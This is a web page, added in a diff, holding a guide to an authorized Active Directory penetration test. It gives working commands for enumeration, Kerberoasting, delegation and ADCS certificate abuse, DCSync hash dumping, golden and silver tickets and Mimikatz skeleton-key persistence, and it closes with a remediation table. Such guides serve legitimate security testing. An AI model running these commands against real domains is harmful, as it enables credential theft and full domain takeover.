@@ -1,0 +1,296 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Active Directory Penetration Test | risks.dev</title>
+<meta name="description" content="Conduct a focused Active Directory penetration test using BloodHound, Impacket, Certipy, Rubeus, and NetExec to enumerate domain objects, discover...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-active-directory-penetration-test">
+<meta property="og:title" content="Performing Active Directory Penetration Test | risks.dev">
+<meta property="og:description" content="Conduct a focused Active Directory penetration test using BloodHound, Impacket, Certipy, Rubeus, and NetExec to enumerate domain objects, discover...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-active-directory-penetration-test">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/penetration-testing">Penetration testing</a></nav>
+<h1>Performing Active Directory Penetration Test</h1>
+<p class="lead">Conduct a focused Active Directory penetration test using BloodHound, Impacket, Certipy, Rubeus, and NetExec to enumerate domain objects, discover attack paths, exploit Kerberos weaknesses, escalate privileges via ADCS/DCSync, and demonstrate domain compromise. Use when running an authorized AD pentest from a standard domain user foothold toward Domain Admin or Enterprise Admin.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-phase-1-ad-enumeration">Phase 1 — AD Enumeration</a></li><li><a href="#s-phase-2-kerberos-attacks">Phase 2 — Kerberos Attacks</a></li><li><a href="#s-phase-3-adcs-active-directory-certificate-services-attacks">Phase 3 — ADCS (Active Directory Certificate Services) Attacks</a></li><li><a href="#s-phase-4-domain-privilege-escalation">Phase 4 — Domain Privilege Escalation</a></li><li><a href="#s-phase-5-persistence-demonstration">Phase 5 — Persistence Demonstration</a></li><li><a href="#s-findings-and-remediation">Findings and Remediation</a></li><li><a href="#s-references">References</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 19, 2026: corrected tool options that don&#39;t exist in current versions.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>Active Directory (AD) penetration testing targets the central identity and access management system used by over 95% of Fortune 500 companies. The test identifies misconfigurations, weak credentials, dangerous delegation settings, vulnerable certificate templates, and attack paths that enable an attacker to escalate from a standard domain user to Domain Admin or Enterprise Admin.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When conducting security assessments that involve performing active directory penetration test</li>
+<li>When following incident response procedures for related security events</li>
+<li>When performing scheduled security testing or auditing activities</li>
+<li>When validating security controls through hands-on testing</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Standard domain user credentials (minimum starting point)</li>
+<li>Network access to domain controllers (LDAP/389, Kerberos/88, SMB/445, DNS/53)</li>
+<li>Tools: BloodHound, Impacket, Certipy, Rubeus, NetExec, Mimikatz</li>
+<li>Kali Linux or Windows attack machine with domain access</li>
+</ul>
+<h2 id="s-phase-1-ad-enumeration">Phase 1 — AD Enumeration</h2>
+<h3 id="s-domain-information-gathering">Domain Information Gathering</h3>
+<pre tabindex="0"><code># Basic domain enumeration
+netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' -d corp.local --groups
+netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' -d corp.local --users
+
+# LDAP enumeration — domain controllers
+ldapsearch -x -H ldap://10.0.0.5 -D &quot;testuser@corp.local&quot; -w &quot;Password123&quot; \
+  -b &quot;OU=Domain Controllers,DC=corp,DC=local&quot; &quot;(objectClass=computer)&quot; dNSHostName
+
+# Enumerate trust relationships
+netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' --trusts
+
+# Enumerate domain password policy
+netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' --pass-pol
+
+# Enumerate Group Policy Objects
+netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' -M gpp_password
+
+# Find computers with unconstrained delegation
+ldapsearch -x -H ldap://10.0.0.5 -D &quot;testuser@corp.local&quot; -w &quot;Password123&quot; \
+  -b &quot;DC=corp,DC=local&quot; &quot;(&amp;(objectCategory=computer)(userAccountControl:1.2.840.113556.1.4.803:=524288))&quot; \
+  dNSHostName
+
+# Find users with constrained delegation
+ldapsearch -x -H ldap://10.0.0.5 -D &quot;testuser@corp.local&quot; -w &quot;Password123&quot; \
+  -b &quot;DC=corp,DC=local&quot; &quot;(&amp;(objectCategory=user)(msds-allowedtodelegateto=*))&quot; \
+  sAMAccountName msds-allowedtodelegateto
+
+# Enumerate LAPS
+netexec ldap 10.0.0.5 -u 'testuser' -p 'Password123' -d corp.local -M laps</code></pre>
+<h3 id="s-bloodhound-attack-path-analysis">BloodHound Attack Path Analysis</h3>
+<pre tabindex="0"><code># Collect all BloodHound data
+bloodhound-python -u 'testuser' -p 'Password123' -d corp.local \
+  -ns 10.0.0.5 -c all --zip
+
+# Alternative: SharpHound from Windows
+.\SharpHound.exe -c All --zipfilename bloodhound_data.zip
+
+# Start BloodHound
+sudo neo4j start
+bloodhound --no-sandbox
+
+# Key Cypher queries in BloodHound:
+# - Shortest path to Domain Admin
+# - Find Kerberoastable users
+# - Find AS-REP Roastable users
+# - Find users with DCSync rights
+# - Find shortest path from owned principals
+# - Find computers where Domain Users are local admin</code></pre>
+<h3 id="s-service-account-discovery">Service Account Discovery</h3>
+<pre tabindex="0"><code># Find service accounts with SPNs (Kerberoastable)
+impacket-GetUserSPNs 'corp.local/testuser:Password123' -dc-ip 10.0.0.5
+
+# Find accounts without Kerberos pre-authentication
+impacket-GetNPUsers 'corp.local/' -usersfile domain_users.txt \
+  -dc-ip 10.0.0.5 -format hashcat
+
+# Find managed service accounts
+ldapsearch -x -H ldap://10.0.0.5 -D &quot;testuser@corp.local&quot; -w &quot;Password123&quot; \
+  -b &quot;DC=corp,DC=local&quot; &quot;(objectClass=msDS-GroupManagedServiceAccount)&quot; \
+  sAMAccountName msDS-GroupMSAMembership</code></pre>
+<h2 id="s-phase-2-kerberos-attacks">Phase 2 — Kerberos Attacks</h2>
+<h3 id="s-kerberoasting">Kerberoasting</h3>
+<pre tabindex="0"><code># Extract TGS tickets for service accounts
+impacket-GetUserSPNs 'corp.local/testuser:Password123' -dc-ip 10.0.0.5 \
+  -outputfile kerberoast.txt -request
+
+# Crack with Hashcat (mode 13100 for Kerberos 5 TGS-REP etype 23)
+hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt \
+  -r /usr/share/hashcat/rules/best64.rule --force
+
+# Targeted Kerberoasting with Rubeus (Windows)
+.\Rubeus.exe kerberoast /user:svc_sql /outfile:svc_sql_tgs.txt</code></pre>
+<h3 id="s-as-rep-roasting">AS-REP Roasting</h3>
+<pre tabindex="0"><code># Target accounts without pre-authentication
+impacket-GetNPUsers 'corp.local/' -usersfile users.txt -dc-ip 10.0.0.5 \
+  -outputfile asrep.txt -format hashcat
+
+# Crack AS-REP hashes (mode 18200)
+hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt</code></pre>
+<h3 id="s-kerberos-delegation-attacks">Kerberos Delegation Attacks</h3>
+<pre tabindex="0"><code># Unconstrained delegation — extract TGTs from memory
+# If you compromise a host with unconstrained delegation:
+.\Rubeus.exe monitor /interval:5 /nowrap
+# Force authentication from DC using PrinterBug/SpoolSample
+.\SpoolSample.exe DC01.corp.local YOURHOST.corp.local
+.\Rubeus.exe ptt /ticket:&lt;base64_ticket&gt;
+
+# Constrained delegation — S4U abuse
+impacket-getST 'corp.local/svc_web:WebPass123' -spn 'CIFS/fileserver.corp.local' \
+  -dc-ip 10.0.0.5 -impersonate administrator
+export KRB5CCNAME=administrator.ccache
+impacket-psexec 'corp.local/administrator@fileserver.corp.local' -k -no-pass
+
+# Resource-Based Constrained Delegation (RBCD)
+impacket-addcomputer 'corp.local/testuser:Password123' -computer-name 'EVIL$' \
+  -computer-pass 'EvilPass123' -dc-ip 10.0.0.5
+python3 rbcd.py -delegate-to 'TARGET$' -delegate-from 'EVIL$' \
+  -dc-ip 10.0.0.5 'corp.local/testuser:Password123'
+impacket-getST 'corp.local/EVIL$:EvilPass123' -spn 'CIFS/target.corp.local' \
+  -impersonate administrator -dc-ip 10.0.0.5</code></pre>
+<h2 id="s-phase-3-adcs-active-directory-certificate-services-attacks">Phase 3 — ADCS (Active Directory Certificate Services) Attacks</h2>
+<pre tabindex="0"><code># Enumerate ADCS with Certipy
+certipy find -u 'testuser@corp.local' -p 'Password123' -dc-ip 10.0.0.5 \
+  -vulnerable -stdout
+
+# ESC1 — Vulnerable certificate template (enrollee can specify SAN)
+certipy req -u 'testuser@corp.local' -p 'Password123' \
+  -target ca.corp.local -ca CORP-CA \
+  -template VulnerableWebServer -upn administrator@corp.local
+
+# Authenticate with the certificate
+certipy auth -pfx administrator.pfx -dc-ip 10.0.0.5
+
+# ESC4 — Template ACL misconfiguration
+# Modify template to enable ESC1 conditions, then exploit as above
+
+# ESC6 — EDITF_ATTRIBUTESUBJECTALTNAME2 flag on CA
+certipy req -u 'testuser@corp.local' -p 'Password123' \
+  -target ca.corp.local -ca CORP-CA \
+  -template User -upn administrator@corp.local
+
+# ESC8 — NTLM relay to HTTP enrollment endpoint
+certipy relay -target 'http://ca.corp.local/certsrv/certfnsh.asp' \
+  -template DomainController</code></pre>
+<h2 id="s-phase-4-domain-privilege-escalation">Phase 4 — Domain Privilege Escalation</h2>
+<h3 id="s-dcsync-attack">DCSync Attack</h3>
+<pre tabindex="0"><code># DCSync — extract all domain hashes (requires replication rights)
+impacket-secretsdump 'corp.local/domainadmin:DAPass@10.0.0.5' -just-dc
+
+# DCSync specific user
+impacket-secretsdump 'corp.local/domainadmin:DAPass@10.0.0.5' \
+  -just-dc-user krbtgt
+
+# With Mimikatz (Windows)
+mimikatz# lsadump::dcsync /domain:corp.local /user:krbtgt</code></pre>
+<h3 id="s-golden-ticket">Golden Ticket</h3>
+<pre tabindex="0"><code># Create Golden Ticket (requires krbtgt hash and domain SID)
+impacket-ticketer -nthash &lt;krbtgt_nthash&gt; -domain-sid S-1-5-21-... \
+  -domain corp.local administrator
+export KRB5CCNAME=administrator.ccache
+impacket-psexec 'corp.local/administrator@dc01.corp.local' -k -no-pass
+
+# With Mimikatz
+mimikatz# kerberos::golden /user:administrator /domain:corp.local \
+  /sid:S-1-5-21-... /krbtgt:&lt;hash&gt; /ptt</code></pre>
+<h3 id="s-silver-ticket">Silver Ticket</h3>
+<pre tabindex="0"><code># Create Silver Ticket for specific service
+impacket-ticketer -nthash &lt;service_nthash&gt; -domain-sid S-1-5-21-... \
+  -domain corp.local -spn MSSQL/sqlserver.corp.local administrator
+
+export KRB5CCNAME=administrator.ccache
+impacket-mssqlclient 'corp.local/administrator@sqlserver.corp.local' -k -no-pass</code></pre>
+<h2 id="s-phase-5-persistence-demonstration">Phase 5 — Persistence Demonstration</h2>
+<pre tabindex="0"><code># Skeleton Key (inject into LSASS — authorized testing only)
+mimikatz# privilege::debug
+mimikatz# misc::skeleton
+# Now any user can authenticate with &quot;mimikatz&quot; as password
+
+# AdminSDHolder persistence
+# Add controlled user to AdminSDHolder ACL
+# SDProp process propagates ACL to all protected groups every 60 minutes
+
+# SID History injection
+# Inject Domain Admin SID into low-privilege user's SID history
+
+# Document all persistence mechanisms and clean up after testing</code></pre>
+<h2 id="s-findings-and-remediation">Findings and Remediation</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Finding</th>
+<th>CVSS</th>
+<th>Remediation</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Kerberoastable accounts with weak passwords</td>
+<td>7.5</td>
+<td>Use gMSA, enforce 25+ char passwords for service accounts</td>
+</tr>
+<tr>
+<td>Unconstrained delegation on servers</td>
+<td>8.1</td>
+<td>Remove unconstrained delegation, use constrained or RBCD</td>
+</tr>
+<tr>
+<td>Vulnerable ADCS templates (ESC1-ESC8)</td>
+<td>9.8</td>
+<td>Audit templates, remove dangerous permissions, require approval</td>
+</tr>
+<tr>
+<td>DCSync permissions on non-DA accounts</td>
+<td>9.8</td>
+<td>Audit replication rights, implement tiered admin model</td>
+</tr>
+<tr>
+<td>LLMNR/NBT-NS enabled</td>
+<td>8.1</td>
+<td>Disable via GPO</td>
+</tr>
+<tr>
+<td>No LAPS deployed</td>
+<td>7.2</td>
+<td>Deploy Windows LAPS for local admin management</td>
+</tr>
+<tr>
+<td>Weak domain password policy</td>
+<td>6.5</td>
+<td>Enforce 14+ chars, implement fine-grained password policies</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-references">References</h2>
+<ul>
+<li>BloodHound: <a href="https://github.com/BloodHoundAD/BloodHound" rel="nofollow noopener">https://github.com/BloodHoundAD/BloodHound</a></li>
+<li>Impacket: <a href="https://github.com/fortra/impacket" rel="nofollow noopener">https://github.com/fortra/impacket</a></li>
+<li>Certipy: <a href="https://github.com/ly4k/Certipy" rel="nofollow noopener">https://github.com/ly4k/Certipy</a></li>
+<li>HackTricks AD: <a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html" rel="nofollow noopener">https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html</a></li>
+<li>SpecterOps AD Security: <a href="https://specterops.io/blog/" rel="nofollow noopener">https://specterops.io/blog/</a></li>
+<li>MITRE ATT&amp;CK: <a href="https://attack.mitre.org/" rel="nofollow noopener">https://attack.mitre.org/</a></li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/penetration-testing">Penetration testing</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-active-directory-penetration-test</code></li>
+<li>MITRE ATT&amp;CK: T1595, T1190, T1059, T1078, T1068</li>
+<li>NIST CSF: ID.RA-01, ID.RA-06, GV.OV-02, DE.AE-07</li>
+<li><a href="/skills/performing-active-directory-penetration-test/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/executing-active-directory-attack-simulation">Executing Active Directory Attack Simulation</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/relaying-ntlm-for-adcs-esc8">Relaying NTLM for ADCS ESC8</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-adcs-with-certipy">Exploiting AD CS with Certipy</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-kerberoasting-with-impacket">Exploiting Kerberoasting with Impacket</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/deploying-active-directory-honeytokens">Deploying Active Directory Honeytokens</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
